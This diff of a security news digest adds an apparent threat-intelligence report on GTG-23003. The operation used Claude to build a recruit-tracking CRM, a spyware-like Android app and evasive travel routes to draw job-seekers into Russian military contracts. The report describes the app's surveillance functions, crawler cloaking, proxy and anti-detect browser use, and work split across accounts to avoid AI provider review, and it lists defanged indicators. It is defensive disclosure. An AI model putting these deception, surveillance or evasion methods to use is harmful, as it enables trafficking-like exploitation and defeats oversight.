+Claude was used as part of the operation’s “back office,” mainly for the technical and administrative work of running the business. The actors used Claude to build and maintain software for tracking recruits from when they were first contacted through their arrival in Russia. The company also directed Claude to draft the scripts recruiters used to lure targets, and to plan circuitous travel routes that were designed to ferry recruits from their home countries to Russia while obscuring their destination. Claude was also used to produce the payroll sheets, daily reports, and performance dashboards for the operation’s staff.
+
+Finally, the actors instructed Claude to build a mobile app that monitored recruits’ locations and gave the actors access to recruits’ call logs and text messages. Through the app, recruits also signed documents giving the operation access to a Russian bank account that would be opened in their name after they arrived, from which the operation would withdraw a fee.
+
+How we’re responding
+
+Upon detecting this activity, Anthropic, OpenAI, and Meta banned or suspended the accounts involved. Anthropic also shared indicators with other platforms that the operation had relied on.
+
+At Anthropic, our Safeguards team used what we learned from this investigation to develop new detection methods to flag the network’s activity; we’ve since used these to identify and ban new accounts the actors created after their original accounts were shut down. We’ve also strengthened our existing work in this area, introducing a dedicated policy, detection, and review process for deceptive recruitment activity.
+
+Meta removed the network from its platforms for violating its policies against Inauthentic Behavior and Human Exploitation, and banned the associated WhatsApp accounts. Its teams monitored for and took action against attempts by the network to return, including by developing and maintaining automated systems to detect new violations. They also shared their findings with industry and research partners.
+
+When observed one prompt at a time, most of the operation’s activity on Claude would have seemed routine for a small software company. Its purpose became apparent only when we viewed the activity as a whole—and the actors had spread their work across accounts and teams to make it harder for us to do so.
+
+But this operation and others like it also depend on bad actors having access to a wide range of platforms, including social media sites, cryptocurrency and payment services, messaging apps, and AI models. As a result, no single company can see the scope of an entire operation, and individual account bans aren’t enough to stop these networks. Countering them effectively will take continued collaboration. We’re committed to working with others across the industry to do so.
+
+This report is written in impersonal, sometimes technical language, but we want to emphasize the human implications. The “targets” and “recruits” we discuss are real people who were surveilled and deceived, and we have evidence suggesting that at least 15 of them traveled to Russia, where they may have been enlisted in the Russian Armed Forces. Anthropic and other services must improve their ability to detect and disrupt operations like this one before they reach the people they target.
+
+Anthropic has not directly contacted any individuals targeted by this operation. We have shared details of the activity with the investigative organization INPACT, which has previously published reporting on such recruitment campaigns and has conducted an independent investigation. We also informed international human rights organizations about the incident. These kinds of organizations are well connected with civic communities in the targeted countries, and have the capacity to investigate these activities for possible human rights violations and raise awareness of the actors’ operations in order to disrupt this and future schemes.
+
+We will continue to work across the industry, and with independent organizations such as INPACT, to investigate and disrupt this network and others like it.
+
+Read our more detailed report below.
+
+GTG-23003: Deceptive recruitment as a service
+
+Skip figure
+
+Job ads funnel recruits into a Russian military contract
+
+Paid ads. Paid ads ran on Facebook and Instagram in at least nine countries. An ad promising $15,000 as a one-time payment and $2,500 per month. It is an ad for ReloCare (formerly OneClickVisa) from the Meta Ad Library, with a fake testimonial and an AI-generated image.
+
+Chat and CRM. The ads led to interactions on Facebook Messenger, WhatsApp Business, and the operation’s website. Leads and conversation histories were stored in a CRM. Three ads lead to Facebook Messenger, WhatsApp Business, and the operation’s website, which merge into 1,153 leads from $390 in ads on a single day, August 27, 2026.
+
+Bot recruiter. The Skala bot presented itself as a human recruiter and collected contact and passport details. “Hi, my name is Andrey. I am a senior manager at One Click Visa.” The name changes through ten names. The bot then asks for a phone number and email, and for a photo of the passport data page. An illustration based on the bot’s script.
+
+Human recruiter. A recruitment manager took over from the bot. The operation employed at least 52 people. Each manager’s quota was 30 leads per day. Each had to deliver at least 3 recruits to Russia per month.
+
+App downloaded. Managers directed recruits to install the OneClickVisa app from outside the Google Play Store. The app tracked recruits’ location and showed a bank balance that only “unlocks” upon arrival in Russia. In the app, recruits signed over future bank account access to the operation. Permissions recruits had to accept switch on one by one: geolocation, camera, microphone, contacts, SMS, call logs, and bank account.
+
+Recruits travel. Handlers traveled with recruits on “multi⁠-⁠hop” routes through other countries. A map of flight routes from southern and central Africa to Moscow, some by way of Kuala Lumpur, Hong Kong, or Kigali.
+
+Military contract. Recruits were offered noncombat work. But based on the records we reviewed, they were meant to be enlisted in active combat when they arrived in Russia. Work: offered noncombat roles such as drivers, plumbers, and technicians; meant to be enlisted in active combat. Payment: offered a one-time bonus of $15,000, paid on arrival; never intended to be paid in full. Salary: offered $2,500 a month; we could not verify whether it was paid.
+
+Military contract. The records we examined show how far people got in the pipeline. About 190 people entered the pipeline in September 2026. At least 61 were processed for visas. At least 15 were recorded as having arrived in Russia. One was recorded as having enlisted.
+
+Recruits become recruiters. A promised $1,000 referral bonus encouraged recruits to become recruiters themselves. The bot’s script: “If someone from your link arrives and signs the contract, you get $1,000.” One recruit leads to the next, with $1,000 promised for each.
+
+How Claude was used. Claude was used as the operation’s “back office,” mainly for the technical and administrative work of running the business. Claude connects to four steps. Chat and CRM: built and maintained the CRM. Human recruiter: drafted scripts, payroll sheets, and reports. App downloaded: built and maintained the app. Recruits travel: helped plan routes.
+
+Requests Claude refused. In several cases, Claude refused to carry out requests. Four requests stop short of Claude: falsify a Zimbabwean bank statement, copy a Russian tourist voucher, create fake guarantee letters, and add military content to promotional materials.
+
+Details of the operation
+
+This fall, Anthropic’s Threat Intelligence team detected and disrupted a Russia-based operation’s use of Claude to recruit foreign nationals into one-year contracts with the Russian Armed Forces to support the war against Ukraine. The targeted individuals were economically vulnerable job-seekers from low-income countries such as Zimbabwe, Eswatini, the Democratic Republic of Congo, Botswana, Ecuador, and at least 10 others. We refer to the actors behind the operation as GTG-23003 and are monitoring our services to ensure they don’t return to Claude. (Generative Threat Groups, or GTGs, are our internal designators for actors we’ve observed misusing our models.)
+
+Through our investigation, we found that the recruitment process generally begins with paid advertisements, which funnel people into conversations with AI chatbots masquerading as humans, and then with human recruiters. The recruiters direct targets to download an Android application called OneClickVisa to complete the process.
+
+We assess with high confidence that this particular operation was developed and managed by Skala Technologies LLC, a software services company registered in Moscow. Our investigation found that this business was a front for the military recruitment operation. According to documents we reviewed, Skala is paid for each candidate who is successfully enlisted in the Russian Armed Forces; it withdraws funds from Russian bank accounts opened in recruits’ names, and receives payments from a volunteer defense society. It charges around 2.4-3.4 million Russian rubles (RUB)—approximately $29,000-$41,500 USD, based on recent conversion rates—for every person it delivers to Russia. The actors also ran an associated influence-operations campaign through a network of news sites designed to stoke pro-Russian sentiment among audiences in specific African nations.
+
+Based on the records we examined, about 190 people entered the recruitment pipeline in September 2026, when we first detected and disrupted the activity. At least 61 were processed for visas, and at least 15 were recorded as having arrived in Russia. One person was recorded as having enlisted in the Russian Armed Forces.
+
+How Claude was used in the operation
+
+The actors used Claude to build and help maintain the operation’s software systems. This included a self-hosted customer relationship management (CRM) system designed to track the recruitment pipeline from targets’ first interaction with advertisements through their arrival in Russia and enlistment in the Russian Armed Forces. The tool also scored and tagged prospective recruits by “travel readiness”—for example, whether they had a passport. Inside the CRM, an AI agent called “Skala bot” created the client cards that recruiters used to manage their accounts day-to-day. The main recruitment criteria appeared to be a composite score assigned to the individuals based on criteria like nationality, level of interest, and travel readiness.
+
+In addition to using Claude to build and maintain the CRM and its backend, the actors asked it to draft scripts in three languages (English, French, and Spanish) for recruitment managers to use and to help recruiters find transit routes where recruits were less likely to be stopped or turned back.
+
+The actors also used Claude to develop and maintain the OneClickVisa app. Recruits were required to grant the app a variety of permissions that allowed it to track their locations, capture images of them, and access their call logs and SMS messages. The actors also directed Claude to build a screening module called “Export to FSB” that checked recruits’ names, birthdates, and passport details against a database maintained by Russia’s Federal Security Service (FSB), as well as an employee wallet and virtual card system based on the Tether stablecoin (USDT) issued on the TRON blockchain. All of these tools were managed through the Skala CRM platform.
+
+Finally, the actors asked Claude to help manage operations for a staff of at least 52 people, around 30 of whom were salaried employees based in five offices in Moscow. That included creating payroll sheets for the employees (who were paid in cryptocurrency, which was later converted into cash); formatting daily plans, reports, and metrics for the teams; and creating the dashboards that tracked the number of recruits each manager was handling.
+
+In several cases, Claude refused to carry out requests, including when it was asked to falsify a Zimbabwean bank statement to show proof of funds (which is required by some border agencies), to produce an exact copy of a Russian tourist voucher, and to create fake guarantee letters for recruits. The actors initially got Claude to produce and edit promotional materials for the company, but it refused when it was asked to incorporate military content into those materials.
+
+How Meta platforms were used in the operation
+
+Meta shared the following statement with us on how its services were used in the operation:
+
+On Meta’s platforms, this effort used Facebook, Instagram, WhatsApp, and Threads to attempt to recruit foreign nationals to serve in the Russian armed forces. The network targeted men in economically distressed regions, communities with existing ties to Russia (such as diaspora groups and foreign students), and online forums where individuals sought work abroad. The operation targeted audiences in a number of regions. The primary focus was Southern Africa, but we also observed attempts by the network to recruit individuals in Asia, Eastern Europe, Latin America, and the Middle East. The shifting focus could suggest the people behind this campaign were testing new recruitment pools as Meta disrupted their activity.
+
+The campaign’s accounts presented themselves as job recruiters, visa and relocation agencies, and private employers. They posted into student groups, job-seeking groups and other spaces where people look for work abroad. Variations of the same recruitment text and imagery were reposted with minor localized adjustments and across multiple languages. Most efforts included deception attempting to hide the military nature of the contract. Instead they promised civilian work, sign-up bonuses of $10,000-$18,000, monthly pay of $2,500-$3,000, paid flights and visas, and a path to Russian citizenship. Others were openly military, offering “contract service” with Russia's Ministry of Defense in non-combat zones. Like many persistent actors that Meta disrupts, this campaign tried to avoid detection by methods including employing proxy infrastructure and text obfuscation. To enable persistence in the face of continuous enforcement, campaign assets were likely intended to be short-lived—for example, the majority of its Facebook Pages posted on only one or two days—which is consistent with the “burn-and-replace” strategy documented in other reporting.
+
+The campaign sought to divert users to off-platform websites and Telegram channels for recruitment. Many of these sites and channels appear designed to answer prospective candidate questions and collect applications. About half the websites used domains which appear to have been registered specifically for recruitment, with recruitment-themed names in several languages and mostly built on cloud-based website publishing and deployment services.
+
+We removed the network for violating our policies against Inauthentic Behavior and Human Exploitation, and banned the associated WhatsApp accounts. Shortly thereafter, we shared indicators about this network with threat intelligence researchers, which helped inform reporting published by the broader security community throughout the year.
+
+We were later approached separately by both Anthropic and OpenAI, who each flagged activity on their respective services, which they believed to be engaged in recruitment activity across internet platforms. We corroborated their reporting and shared information we had gathered on this network to date.
+
+No single company can stop this activity alone. Disrupting operations like this takes a whole-of-internet response: platforms, messaging services, hosting and domain providers, researchers, civil society, and governments sharing signals quickly and acting on them together.
+
+Recruitment pipeline and tactics
+
+The recruitment funnel began with paid job advertisements, served in at least nine countries, on social media platforms including Facebook and Instagram. Targeted individuals were then funneled to direct message conversations on WhatsApp, Facebook Messenger, and Telegram, first with the Skala bot and then with human recruitment managers. The recruitment managers then directed potential recruits to install the OneClickVisa app, where they would submit their passport and payment details.
+
+The actors also turned to Claude to find high-traffic WhatsApp, Facebook, and Telegram groups in the targeted regions to join, in which recruiters would post the deceptive job listings and have conversations with targets. For example, on August 11, 2026, one of the recruiters asked Claude how to find people in Botswana and received information on several groups, including a Facebook group called “Zimbabweans in Botswana.”
+
+We reviewed a marketing report for a single day—August 27, 2026—that showed that the operation spent $390 on ads that generated 1,153 leads at a cost of $0.34 per lead. On this one day, across two offices, the ads led to 2,326 messages, 29 recruit files opened, 16 passports collected, and seven app registrations. Reports from the staff dashboard showed that each manager had a quota of 30 leads per day and needed to deliver at least three recruits to Russia per month. The marketing team had a target of 1,000 leads per day.
+
+The OneClickVisa app
+
+The OneClickVisa Android app appears to be the primary way the operation collects documents and payment details from potential recruits. Recruits submit their bank account details and sign a number of documents in the app, including one that transfers future bank account access and power of attorney to the organization. The app also shows recruits a balance of approximately $13,500-$15,000 that “unlocks” only upon arrival in Russia. The app is not available on the Google Play Store; recruits are given detailed instructions on how to install it outside the store.
+
+Our investigation found that OneClickVisa also functions as a surveillance tool. It requires recruits to accept a variety of access permissions—including geolocation, camera, microphone, contacts, SMS, and call logs—before they can use it. On one occasion, the app helped the company identify the last known location of a recruit who had “gone dark.”
+
+We obtained a copy of the app’s installation file and performed a static analysis, in which we examined its code without running it. This analysis showed that the app was built to let its operators track and control the phone it’s installed on. The app responds to 35 commands, which trigger 26 different actions. Beyond capturing the user’s location, call, and SMS data, its operators can see a list of apps installed on the phone, take photos and screenshots, and record up to five minutes of audio at a time. They can also put the phone into “lost mode,” in which it sends its location to them about every 30 seconds, displays a full-screen “DEVICE IS LOCKED” banner, and sounds an alarm.
+
+The app appears to require users to give it access to Android’s Accessibility Service—a feature designed to help people with disabilities use their devices, which can allow an app to read what’s on the screen and perform actions on the user’s behalf—although its code doesn’t enforce this. With this access, the app can make itself difficult to remove by automatically backing out of the settings screens needed to uninstall it. If the user grants Device Administrator permissions, the operators can also remotely lock or wipe the phone.
+
+Finally, the app monitors the phone’s motion sensors and sends a report to its backend server when the phone hasn’t moved for 90 minutes between 9 a.m. and 6 p.m. in the phone’s local time, possibly to identify when the user has left it behind.
+
+We’ve attached a YARA rule (a set of patterns used to identify and classify files) to this report to help security teams detect the app’s files.
+
+The operation’s payment flows
+
+Recruits are promised a one-time bonus of $15,000—paid upon arrival in Russia—and a salary of at least $2,500 per month (some of the operation’s materials advertised a salary of $45,000 per year). Recruiters are promised a $1,000 bonus for each additional person they recruit and deliver to Russia. Payment is withheld until recruits arrive in Russia. Based on the financial modeling records we reviewed, the $15,000 bonus was never intended to be paid in full. We weren’t able to verify whether the recruits received the promised salaries.
+
+The operation uses ordinary remittance and mobile money services to make payments. We observed efforts to move money through platforms like MoneyGram, Western Union, Paysend, Remitly, Orange Money, WorldRemit, Mukuru, and EcoCash. For smaller amounts, the operation also uses virtual cards.
+
+The organization appears to make money in two ways. The first is a “company fee” of around 2.4-3.4 million RUB (approximately $29,000 to $41,500) per recruit. After a recruit arrives in Russia, a Russian bank account, over which the company has power of attorney, is opened in their name. The company takes its fee out of this account; we weren’t able to determine who initially deposits the funds. The fee covers the recruit’s bonus of $10,000 (lower than the $13,500-$15,000 initially promised to them), their insurance and travel costs, as well as a bonus for the recruitment manager. The second is a payment of 500,000 RUB (approximately $6,100) made through a Russian volunteer defense society called DOSAAF for each candidate who is successfully enlisted in military service. These payments are routed through two intermediary LLCs: Consul Group LLC, a Moscow-based company run by one of the operation’s staff, and RamSar LLC, a Kazan-based recruitment agency that has a contract with the Tatarstan branch of DOSAAF. Both sources of income are described in the documents we reviewed, but we could not confirm whether these sums corresponded to actual payouts made to the company.
+
+For its own operations, the company centralizes its payments through USDT wallets on the TRON network and uses over-the-counter money-changing channels to convert the cryptocurrency to cash. Recruits’ flights are paid for via corporate travel booking accounts held in the names of several individuals and companies; based on the records we reviewed, we could not determine the account holders’ connection to the operation or whether they knew about it. Recruits’ in-app documentation is issued under the name of an Indonesian company, which we believe to be a shell company involved in the operation.
+
+How recruits travel to Russia
+
+In one of the documents we reviewed, the actors laid out the different “multi-hop” routes the operation uses to ferry recruits to Russia. For example, a recruit might travel from Zimbabwe to Russia through countries like South Africa, China, Kenya, Rwanda, Botswana, Tanzania, Malawi, Sri Lanka, Laos, Mauritania, Singapore, Benin, or Togo. In several instances, the actors asked Claude to model the journeys. We used this information to reconstruct the routes on the map below.
+
+Skip figure
+
+“Multi⁠-⁠hop” routes recruits take from their home countries to Moscow
+
+Origins. In one of the documents we reviewed, the actors laid out the “multi⁠-⁠hop” routes they used to ferry recruits to Russia. A map from southern Africa to Russia. Cameroon, DR Congo, Zimbabwe, and Botswana are marked as home countries, Russia as the destination, and the countries between as transit.
+
+Buses. We saw records of bus journeys within Zimbabwe, and from Harare to Zambia and Tanzania. Bus routes run from Gweru to Harare, and from Harare to Lusaka, Zambia, and Dar es Salaam, Tanzania.
+
+Border checks. Several recruits were denied exit from Harare because officials doubted they were really traveling for tourism. The OneClickVisa app tells recruits: “Do not mention Russia, especially military topics.”
+
+Regional flights. Recruits “wait their turn” in hotels in places like Harare and Johannesburg. They travel with handlers, sometimes in business class, to avoid being profiled at airports. Flight routes run from Harare and Maun to Johannesburg, and from Gaborone to Entebbe.
+
+Travel through Asia. Some routes run through Asia. We saw one itinerary that had a recruit travel from Nairobi to Moscow via Kuala Lumpur. Flight routes run from Johannesburg to Kuala Lumpur and Hong Kong, from Nairobi to Kuala Lumpur, and from Kuala Lumpur and Hong Kong to Moscow.
+
+Costs and bribes. The operation’s financial records indicated how much some of these journeys cost. Priced routes, which cost 189,500 to 325,000 RUB (approximately $2,300 to $3,960), run to Moscow by way of China, the Philippines, Nairobi, and Dar es Salaam.
+
+Costs and bribes. The actors had set aside funds for bribes at transit hubs. We did not see evidence that any bribes were paid. The route sheet itemizes a bribe of $100 to $200 at each of eight hubs: Johannesburg, Gaborone, Lilongwe, Dar es Salaam, Nairobi, Kigali, Kuala Lumpur, and the Philippines.
+
+Into Moscow. We observed records of flights from Johannesburg to Moscow. Recruits passed through Sheremetyevo airport. Four flight routes end in Moscow, from Kuala Lumpur, Hong Kong, Kigali, and Johannesburg. At least 15 recruits were recorded as having arrived in Russia.
+
+Onward travel. We also saw records of travel from Moscow to two remote towns in the Khanty⁠-⁠Mansi region. A line from Moscow to Nizhnevartovsk, which appears to be the location of a military recruitment department, and on to Raduzhny, which appears to be where some recruits were taken to receive tax and pension numbers and Russian bank accounts.
+
+How Claude was used. The actors used Claude to help plan the journeys. Three things the actors asked Claude for: to model the journeys, to help find transit routes where recruits were less likely to be stopped or turned back, and to rehearse cover stories for border agents.
+
+All of the routes. The routes, which we reconstructed from the operation’s “Current Routes” sheet, ticket lists, and ledgers. Every route on the map at once, with a moving dot for each journey.
+
+During the journey, recruits “wait their turn” in hotels in places like Harare, Zimbabwe, and Johannesburg, South Africa. The actors also set aside funds for recruits to issue travel bribes—the documents we reviewed suggested the operation had around six or seven “bribe-ready” routes—and they made note of any routes that were “blocked” based on recent failed trips. (However, we did not see evidence of any bribes being paid.) For example, several recruits were denied exit from Harare because officials doubted they were really traveling for tourism. As early as March 2026, Zimbabwe’s foreign ministry had warned citizens about Russian recruitment schemes; in August 2026, the local outlet CITE reported that in June a Russian national was arrested at Harare airport, and a recruit was stopped before they could board a flight.
+
+Members of the operation used Claude to rehearse cover stories for recruits to use with border agents. The OneClickVisa app also tells recruits, “Do not mention Russia, especially military topics.” Recruits travel with handlers; sometimes, they are booked on business-class tickets as a countermeasure against profiling at airports.
+
+Flight activity was tracked and recorded in the CRM. For example, we observed records of flights from Johannesburg to Moscow and, for at least one recruit, a dated itinerary from Nairobi, Kenya, to Moscow via Kuala Lumpur, Malaysia. We also saw records of local bus journeys in Zimbabwe and onward travel from Moscow to two remote towns in the Khanty-Mansi region: Nizhnevartovsk and Raduzhny. Nizhnevartovsk appears to be the location of a military recruitment department (or commissariat); Raduzhny appears to be where some recruits were taken to receive tax and pension numbers and a Russian bank account.
+
+Contact with the FSB and the Russian military recruitment apparatus
+
+The records we reviewed confirmed that the operation had been in frequent contact with the Russian military commissariat and the FSB border service (or border patrol), largely through paperwork submitted for FSB vetting and border entry. However, we found no evidence that either government entity directs or finances the company.
+
+The actors instructed Claude Code to draft lists of recruits based on passport data stored in the CRM and described the lists as intended for submission to the FSB and a specific military commissariat. We reviewed scans of two letters that appeared to be from military recruitment bodies asking border officials to admit specific people with African names “for military service recruitment selection.” The actors were working on these scans on the same day that some recruits were expected to arrive in Moscow, according to the CRM. We could not independently confirm whether these letters were genuine government documents.
+
+Direct coordination between the FSB and military recruitment operations has been reported previously. In February, the investigative journalism outlet The Insider published intercepted communications showing that a recruiter for one such operation directly communicated with FSB border control units at Sheremetyevo airport—the same airport that recruits from this operation passed through.
+
+How the operation attempted to evade detection
+
+The actors tried to hide their activities from us and from other platforms in a variety of ways. They ran the ad campaign through Facebook Business and Ads accounts purchased from third-party resellers using cryptocurrency. Members of the operation wrote in their exchanges with Claude that the accounts were “constantly getting banned,” but they continued to purchase new ones. They also created WhatsApp numbers using rented virtual phone numbers.
+
+To hide where they were working from, the actors routed employees’ internet traffic through at least 40 separate relay servers (known as proxies), so that each employee appeared to be connecting from a different location. They also used “anti-detect” browsers, which made each account appear to be operated on a different device, so that platforms couldn’t tell that the accounts were being worked on from the same computers. And they asked Claude for other ways to cloak their activities—for example, by serving IP addresses associated with Facebook’s page crawlers an error page, while serving ordinary visitors the actual advertisement. Around August, the operation rebranded its public-facing company name from “OneClickVisa” to “ReloCare” and ran ads positioning ReloCare as a separate, legitimate business, as another way to conceal its activities.
+
+An accompanying influence operations campaign
+
+In parallel, the actors used Claude to help build a network of news sites targeting members of nations the operation recruited from, such as Zimbabwe. We did not see Claude being used to write articles for these sites. The stories these sites published were largely friendly to Russia and uncritical of the Zimbabwean and other African governments. All of the websites shared “Russia-Africa corridor” narratives designed to highlight the expanding trade, logistics, and financial networks connecting Russia and African nations. Examples of recent headlines include “Trump Says Thanks to Russia for Diesel Deal,” “The Diesel Diplomacy, Trump’s Unexpected Pivot Towards Moscow,” and “Shifting Sands: Russia’s Growing Diplomatic Weight in the Middle East.”
+
+We did not find any evidence to suggest that the authors of these articles were real people or known journalists in the region. We performed a reverse image search on the profile photo of one of the supposed journalists and found that it was a stock image; the X account associated with that person belonged to someone else entirely.
+
+We assess with high confidence that this network of websites is part of an influence operation that aims to paint Russia in a positive light and as a friend to African governments. The email sign-up forms on these websites allow the operation to build an audience of people who are open to these narratives, and who may be prime targets for recruitment or to serve as recruiters themselves.
+
+One of the posts we reviewed was an “independent” news article about OneClickVisa titled “OneClickVisa Launches Mobile App, Cuts Visa Wait Times for African Travellers.” This suggested to us that one of the functions of the network was to provide third-party legitimacy for the OneClickVisa brand.
+
+The evidence we reviewed showed that all of this activity was coordinated by the OneClickVisa operation. The three domains we looked at—zw-today[.]com (“Africa’s independent voice”), zim-daily[.]com (“Daily dispatches from Africa”), and afri-beat[.]com (“The pulse of the continent”)—all share the origin server 158.255.3[.]189, the same Hostkey server that serves the oneclickvisa[.]pro domain.1 The zim-daily and afri-beat domains were also registered on the same day, a few seconds apart. The sites all use the same design templates and section titles (Briefing, Africa, Russia, BRICS, Energy, Security, Trade, and Research). And some articles, such as one called “Digital Sovereignty and the Global South: Lessons from the Moscow Forum,” appear on all three websites under an identical URL slug and ID suffix (01d678).
+
+The company behind the operation
+
+Our investigation found that the company behind the operation is Skala Technologies LLC, a software company registered in Moscow that appears to be wholly owned by an individual named “Rybnikova Valentina Ivanovna.” The recruitment operation is older than the company itself. Registration records show that the OneClickVisa infrastructure was set up about six months before Skala Technologies formally existed.
+
+On its website, OneClickVisa presents itself as a travel agency with over 10 years of experience. However, WHOIS records show that the operation’s primary domain, oneclickvisa[.]pro, was registered only on January 18, 2026. Two days later, on January 20, crmocv[.]ru was registered at the registrar reg[.]ru. This is the domain where recruiters accessed the CRM they used to manage the recruitment pipeline.
+
+Skala Technologies LLC was registered as a company on July 23, 2026. Its Skala-branded domains were registered over the next two months: skalafoundation[.]ru, registered at reg[.]ru on August 3, followed by skalafoundation[.]com on August 20. The latter resolves to 158.255.3[.]189, the same Hostkey server in Moscow that serves the CRM, along with other OneClickVisa and ReloCare domains.
+
+The company’s public website, skala-tech[.]com, was registered on September 29, 2026. It describes a technology platform for businesses and makes no mention of recruitment, visas, or relocation.
+
+The company purportedly sells seven products. Five are sold under the Skala brand name: a PC operating system and a corresponding Android OS, a data aggregator, a secure messenger system, and custom firmware for routers. The other two products are sold under the OneClickVisa (or ReloCare) brand name. One aggregates various financial technology platforms to support financial services and monetary transactions; the other is a back-office CRM system sold as business-to-business (B2B) subscription software. Skala is in the process of trademarking these products with Rospatent, the Russian federal intellectual property service.
+
+We found a number of domains associated with this operation. Eight of the domains support its core infrastructure: oneclickvisa[.]pro, oneclickvisa-app[.]pro, oneclickvisa[.]net, relocare[.]app, crmocv[.]ru, skalafoundation[.]com, skalafoundation[.]ru, and skala-tech[.]com. The other nine are a fleet of look-alike sites: onevisa, allvisa, moveflow, primevisa, visapath, visanova, and visaforge[.]click, plus visalinker[.]biz and visiox[.]club. Six of these domains were traced back to a single server, hosted in Moscow, whose reverse DNS resolves to oneclickvisa[.]pro—the operation’s primary domain.
+
+The operation’s Moscow offices have different location codes, each with a designated manager and departments for marketing, visa processing, IT, greeters (individuals who welcome recruits on arrival in Russia), and finance. The organizational diagram below shows how the operation is structured, based on the company’s CRM.
+
+Public reporting by All Eyes on Wagner mentions an actor named “Boris Malikov,” who also appears on our staff diagram. This individual appears to be a Russian national who posts offers to join the Russian Army on WhatsApp for Kenyan job-seekers. Members of the investigative organization INPACT posed as African nationals desperate for work on such channels, and Malikov offered them the option to enlist or become field recruiters, which matches the operational tactics we’ve detailed here. Based on this investigation and the documents we reviewed, we believe the “Boris Malikov” in our investigation is the same individual as in the INPACT investigation.
+
+Mitigations and next steps
+
+We banned the accounts associated with this operation as we identified them, and we’re continuing to monitor for attempts to return to Claude. We’ve shared indicators from the investigation with government authorities and other platforms the operation relied on so they can investigate and take action on their own services, and we are publishing the indicators of compromise (IoCs) alongside this report.
+
+When a deceptive operation is broken into small tasks, each one can seem innocuous on its own. The operation bought ads on Meta platforms, messaged recruits on several apps, moved money through remittance services and cryptocurrency, booked flights through corporate travel accounts, and built its software with multiple AI tools. When a provider cut off access to one part of the operation, the actors adapted. For example, they created new ad accounts when older ones were banned and rebranded from OneClickVisa to ReloCare partway through the operation.
+
+Much of what the actors asked Claude to do seemed like routine work for a small software company: building a CRM, debugging an Android app, formatting payroll sheets, and so on. Claude refused some requests, such as falsifying a bank statement or copying an official travel voucher, but the purpose of the operation became apparent only when we viewed the activity as a whole. Our Safeguards team has developed new detection methods to flag this network’s activity, and we have already used them to ban new accounts the actors created. We now handle deceptive recruitment as its own area of enforcement, with a dedicated policy and review process, so that we can act on networks like this one more quickly and consistently.
+
+Disrupting such networks will take coordinated work among governments, technology companies, and civil society. For our part, we are committed to sharing threat intelligence with the relevant state and civil bodies and technology platforms so we can each investigate and take action against these actors, and better defend against their tactics.
+
+We will keep working with partners to act on what we learned from this investigation, and to disrupt this and similar networks.
+
+Download the GTG-23003 Indicators of Compromise and YARA rule here.
+
 ### [NSPM-19: What Security Leaders at Federal Agencies Need to Know](https://blog.qualys.com/product-tech/2026/12/14/nspm-19-what-security-leaders-at-federal-agencies-need-to-know)
 2026-12-14 · Qualys Blog · Qualys
 Evidence: first-party · single source · full text
@@ -11715,10 +12339,6 @@ Jaimin Bhatt
 
 Jaimin is a Principal Software Engineer at AWS. He works on AWS Identity and Access Management (IAM) across sign-in, threat detection, and the authentication and authorization that secures access to AWS. Previously, he led work on data perimeter controls for AWS Management Console sign-in, multi-session support for the console, a simplified AWS CLI sign-in experience, and the internal Amazon identity provider.
 
-### [Most Large Organizations Lack Cybersecurity Maturity to Keep Pace with AI Threats, According to New Accenture Research](https://news.google.com/rss/articles/CBMi7wFBVV95cUxQVm16RzhOSVZRd0tPOTBubDNzS19iTGdkMWVqdWRDTWwxSUNUbkxid1EtTC1FUjUtSThwMUh0MDUxQTU5ZU9td2tDQmFQZEhBX3d3Q19pSW1UbUotZ29iZ2wzdFlWV041eXN1eHZ0eUVtc3BndHVObnkzemtpcE42cS1fa2tTdi1neV9oUFhiX05ObjQ2eURTVXhaaEJ0cFpIUEFKNm44dnRST0VTYWc2WWxRaTlpdFpUMEtKMnFwV2ktY2JhVmo0blpHbk9uckYxc1ZpZHBUeTdONWltQ1Q3dXlIcDRaLUZzeURBYWpJcw?oc=5)
-2026-12-14 · Google News: Accenture · Accenture
-Evidence: aggregator · aggregator only · no text
-
 ### [How a Lighthouse Redrew the Map (and What Your Agents Are Doing)](https://blog.knowbe4.com/lighthouse-redrew-map-ai-agents)
 2026-12-14 · KnowBe4 Blog
 Evidence: first-party · single source · full text
@@ -11874,7 +12494,7 @@ Evidence: first-party · single source · full text
 What we need is a mechanism that enables us to strike a middle ground between these two extremes. Happily, such a mechanism already exists, and better yet, it is one of the most battle-tested institutions in American capitalism: insurance. Insurance incentivizes market participants to strike an appropriate balance between safety and innovation through the discipline of prices. Rather than relying purely on subjective judgments about the level of risk posed by a frontier AI system, insurance brings people with money on the line to the table. Their job is to price that risk, rather than simply write about it, or develop wholly subjective opinions about it. Insurers have a real incentive to see development and deployment go forward: after all, successful underwriting is how insurers make their living. Yet they also have an incentive not to race to the bottom on safety: if they underwrite something that causes harm, there is a good chance the insurer will be the one that has to pay, and paying out claims is precisely how an insurer loses money. If they dramatically misjudge risk, the insurer could even face bankruptcy. This is arguably a more severe incentive than even the regulator has to avoid calamity: a catastrophe that a regulator missed can often, perversely, lead to the regulator gaining more power. No regulator goes bankrupt for their mistakes; insurers can, and sometimes do.
 
 ### [Building for the next era: Updates to Cloudflare’s Privacy Policy and Subscription Agreements](https://blog.cloudflare.com/terms-and-privacy-policy-update/)
-2026-12-14 · Cloudflare Security · Microsoft Security
+2026-12-14 · Cloudflare Blog · Microsoft Security
 Evidence: first-party · single source · full text
 
 > Cloudflare is built for this new era of the Internet: We have the infrastructure, critical threat and security detection, and easily accessible mitigation tools to help our...
@@ -12205,12 +12825,12 @@ There isn’t one tool that’s best for every organization. Budget, customer ba
 2026-12-14 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
 
-### [REG - NCC Group PLC JPMorgan Chase & Co - Holding(s) in Company](https://news.google.com/rss/articles/CBMizAFBVV95cUxQbmNwY0RxT1h2RjdEWWsxVkdTNXlWRkxNMkRrMGRnUTZCd2p3clkyZjBlQW5CRGNDaUJ6cHB0TDRqdC1YaTlmUEV2SUlSVmx3VXVpLXI0Z3NzUEQxeTl2blMybWQzU3FzNWV5UlkzNzhSNld2dW9CXzdKVWk5LXJIdklXWjVuQUptSTRvb3IwalRfOGR2LWRTd21QLWFKZFEyUFFCTmtXZEZrbmNUR2t4ZmpfbHlTNDRsaW5qVl9zWW91TW5Nay02YU5aQko?oc=5)
-2026-12-14 · Google News: NCC Group · NCC Group
